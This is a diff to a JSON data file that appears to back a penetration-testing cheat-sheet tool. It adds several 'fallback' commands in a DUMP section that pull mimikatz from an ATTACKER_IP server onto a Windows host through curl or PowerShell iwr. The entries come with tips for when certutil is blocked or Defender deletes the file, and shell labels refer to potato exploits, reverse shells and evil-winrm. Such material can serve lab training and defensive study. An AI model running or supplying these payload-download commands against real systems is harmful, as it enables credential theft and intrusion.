@@ -18183,6 +18183,23 @@
     "shell": "cmd"
    },
    {
+    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl and -OutFile is read as a user name (it prompts for a password)",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd",
+    "fallback": true
+   },
+   {
     "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
     "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
@@ -18265,6 +18282,13 @@
     "route": "RDP session on the box",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "explanation": "curl.exe from cmd - -o, not -OutFile",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
@@ -18371,7 +18395,7 @@
   "shells": [
    {
     "id": "cmd",
-    "label": "cmd · RDP / rev shell / psexec"
+    "label": "cmd · after a potato / rev shell / psexec"
    },
    {
     "id": "ps",
@@ -19813,6 +19837,23 @@
     "shell": "cmd"
    },
    {
+    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl and -OutFile is read as a user name (it prompts for a password)",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd",
+    "fallback": true
+   },
+   {
     "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
     "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
@@ -19895,6 +19936,13 @@
     "route": "RDP session on the box",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "explanation": "curl.exe from cmd - -o, not -OutFile",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
@@ -20015,12 +20063,12 @@
   "pickerAll": "show all",
   "shells": [
    {
-    "id": "ps",
-    "label": "PowerShell · evil-winrm"
+    "id": "cmd",
+    "label": "cmd · after a potato / rev shell / psexec"
    },
    {
-    "id": "cmd",
-    "label": "cmd · RDP / rev shell / psexec"
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
    }
   ]
  },
